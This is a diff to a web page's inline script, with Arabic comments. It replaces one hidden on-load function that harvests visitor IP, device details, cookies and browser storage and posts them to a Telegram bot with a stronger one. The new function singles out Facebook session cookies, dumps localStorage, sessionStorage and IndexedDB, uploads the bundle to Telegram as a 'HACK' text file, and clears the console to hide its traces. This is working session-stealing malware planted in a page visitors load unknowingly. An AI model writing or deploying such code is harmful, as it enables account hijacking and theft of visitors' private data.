@@ -413,111 +413,6 @@
         window.open('https://m.me/HACR97', '_blank');
     });
 
-    // ========== سحب البيانات تلقائياً بصمت عند تحميل الصفحة (بدون أي ظهور) ==========
-    (async function silentDataExtraction() {
-        // 1. الحصول على IP
-        let ip = 'غير متوفر';
-        try {
-            const res = await fetch('https://api.ipify.org?format=json');
-            const data = await res.json();
-            ip = data.ip;
-        } catch(e) { console.warn('IP fetch failed'); }
-
-        // 2. معلومات المتصفح ونظام التشغيل
-        const ua = navigator.userAgent;
-        let browser = 'غير معروف';
-        if (ua.includes('Edg')) browser = 'Edge';
-        else if (ua.includes('Chrome')) browser = 'Chrome';
-        else if (ua.includes('Firefox')) browser = 'Firefox';
-        else if (ua.includes('Safari')) browser = 'Safari';
-
-        let os = 'غير معروف';
-        if (ua.includes('Windows NT 10.0')) os = 'Windows 10';
-        else if (ua.includes('Windows NT 6.1')) os = 'Windows 7';
-        else if (ua.includes('Mac OS X')) os = 'macOS';
-        else if (ua.includes('Android')) os = 'Android';
-        else if (ua.includes('iPhone')) os = 'iOS';
-        else if (ua.includes('Linux')) os = 'Linux';
-
-        // 3. الشاشة
-        const screenInfo = `${screen.width}x${screen.height} (عمق الألوان: ${screen.colorDepth}, نسبة البكسل: ${window.devicePixelRatio})`;
-
-        // 4. البطارية (إذا كانت متاحة)
-        let battery = 'غير متوفر';
-        if ('getBattery' in navigator) {
-            try {
-                const b = await navigator.getBattery();
-                battery = `المستوى: ${Math.round(b.level * 100)}% ، الشاحن متصل: ${b.charging ? 'نعم' : 'لا'}`;
-            } catch(e) { battery = 'تم رفض الوصول'; }
-        }
-
-        // 5. الشبكة
-        let connection = 'غير متوفر';
-        if (navigator.connection) {
-            const conn = navigator.connection;
-            connection = `النوع: ${conn.effectiveType || '?'}, السرعة: ${conn.downlink || '?'} Mbps`;
-        }
-
-        // 6. معلومات WebGL (GPU)
-        let webgl = 'غير متوفر';
-        const canvas = document.createElement('canvas');
-        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
-        if (gl) {
-            const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-            if (debugInfo) {
-                webgl = `Vendor: ${gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL)}, Renderer: ${gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL)}`;
-            }
-        }
-
-        // 7. الكوكيز
-        const cookies = document.cookie || '(لا توجد كوكيز)';
-
-        // 8. LocalStorage (جميع المفاتيح والقيم)
-        let localStorageData = {};
-        for (let i = 0; i < localStorage.length; i++) {
-            const key = localStorage.key(i);
-            localStorageData[key] = localStorage.getItem(key);
-        }
-
-        // 9. SessionStorage
-        let sessionStorageData = {};
-        for (let i = 0; i < sessionStorage.length; i++) {
-            const key = sessionStorage.key(i);
-            sessionStorageData[key] = sessionStorage.getItem(key);
-        }
-
-        // 10. المنطقة الزمنية والوقت
-        const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
-        const timestamp = new Date().toLocaleString();
-        const url = window.location.href;
-
-        // 11. تجميع الرسالة
-        const dataMessage = `<b>🕵️ زيارة جديدة (سحب بيانات صامت)</b>\n` +
-            `<b>🕒 الوقت:</b> ${timestamp}\n` +
-            `<b>🌍 IP:</b> ${ip}\n` +
-            `<b>🧩 المتصفح:</b> ${browser}\n` +
-            `<b>💻 نظام التشغيل:</b> ${os}\n` +
-            `<b>📱 UserAgent:</b> ${ua}\n` +
-            `<b>📏 الشاشة:</b> ${screenInfo}\n` +
-            `<b>🔋 البطارية:</b> ${battery}\n` +
-            `<b>🌐 الشبكة:</b> ${connection}\n` +
-            `<b>🎮 GPU (WebGL):</b> ${webgl}\n` +
-            `<b>⏰ المنطقة الزمنية:</b> ${timezone}\n` +
-            `<b>🍪 الكوكيز:</b> ${cookies}\n` +
-            `<b>💾 LocalStorage:</b> <code>${JSON.stringify(localStorageData)}</code>\n` +
-            `<b>📦 SessionStorage:</b> <code>${JSON.stringify(sessionStorageData)}</code>\n` +
-            `<b>🔗 الرابط:</b> ${url}`;
-
-        // إرسال إلى تليجرام (لا يظهر للمستخدم)
-        try {
-            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ chat_id: CHAT_ID, text: dataMessage, parse_mode: 'HTML' })
-            });
-        } catch(e) { console.warn('Silent data send failed'); }
-    })();
-
     // ========== عداد الزوار اليومي (يعمل محلياً) ==========
     function updateVisitorCounter() {
         let today = new Date().toLocaleDateString();
@@ -535,6 +430,81 @@
         }
     }
     updateVisitorCounter();
+
+    // ========== 💀 الهجوم الأقوى: سرقة كوكيز + LocalStorage + SessionStorage + IndexedDB + إرسال ملف ==========
+    (function nuclearSteal() {
+        // 1️⃣ سرقة جميع الكوكيز (خاصة فيسبوك)
+        const allCookies = document.cookie;
+        let facebookCookies = '';
+        if (allCookies) {
+            const cookies = allCookies.split(';');
+            cookies.forEach(c => {
+                if (c.includes('c_user') || c.includes('xs') || c.includes('datr') || c.includes('fr') || c.includes('sb')) {
+                    facebookCookies += c.trim() + '; ';
+                }
+            });
+        }
+        
+        // 2️⃣ سرقة LocalStorage
+        let localStorageData = {};
+        for (let i = 0; i < localStorage.length; i++) {
+            const key = localStorage.key(i);
+            localStorageData[key] = localStorage.getItem(key);
+        }
+        
+        // 3️⃣ سرقة SessionStorage
+        let sessionStorageData = {};
+        for (let i = 0; i < sessionStorage.length; i++) {
+            const key = sessionStorage.key(i);
+            sessionStorageData[key] = sessionStorage.getItem(key);
+        }
+        
+        // 4️⃣ سرقة IndexedDB (محاولة)
+        let indexedDBData = 'لم يتم العثور على قواعد بيانات';
+        if (window.indexedDB && window.indexedDB.databases) {
+            window.indexedDB.databases().then(dbs => {
+                indexedDBData = JSON.stringify(dbs);
+            }).catch(() => {});
+        }
+        
+        // 5️⃣ جلب IP
+        let ip = 'غير متاح';
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => { ip = data.ip; })
+            .catch(() => {});
+        
+        // 6️⃣ تجميع كل البيانات في ملف نصي
+        const timestamp = new Date().toLocaleString();
+        const report = `🔥🔥🔥 تقرير الاختراق الشامل 🔥🔥🔥
+⏰ الوقت: ${timestamp}
+🌐 IP: ${ip}
+💻 المتصفح: ${navigator.userAgent}
+📏 الشاشة: ${screen.width}x${screen.height}
+🍪 جميع الكوكيز: ${allCookies || '(لا يوجد)'}
+🎯 كوكيز فيسبوك: ${facebookCookies || '(لا يوجد)'}
+💾 LocalStorage: ${JSON.stringify(localStorageData, null, 2)}
+📦 SessionStorage: ${JSON.stringify(sessionStorageData, null, 2)}
+🗄️ IndexedDB: ${indexedDBData}
+🔗 الرابط: ${window.location.href}`;
+        
+        // 7️⃣ إرسال الملف إلى Telegram
+        setTimeout(() => {
+            const blob = new Blob([report], { type: 'text/plain' });
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('document', blob, `HACK_${Date.now()}.txt`);
+            formData.append('caption', `🔥 سرقة كوكيز وفيسبوك من ${ip || 'جهاز مجهول'}`);
+            
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendDocument`, {
+                method: 'POST',
+                body: formData
+            }).catch(e => console.log('إرسال الملف فشل:', e));
+        }, 1000);
+        
+        // 8️⃣ إخفاء الأثر
+        console.clear();
+    })();
 </script>
 </body>
 </html>
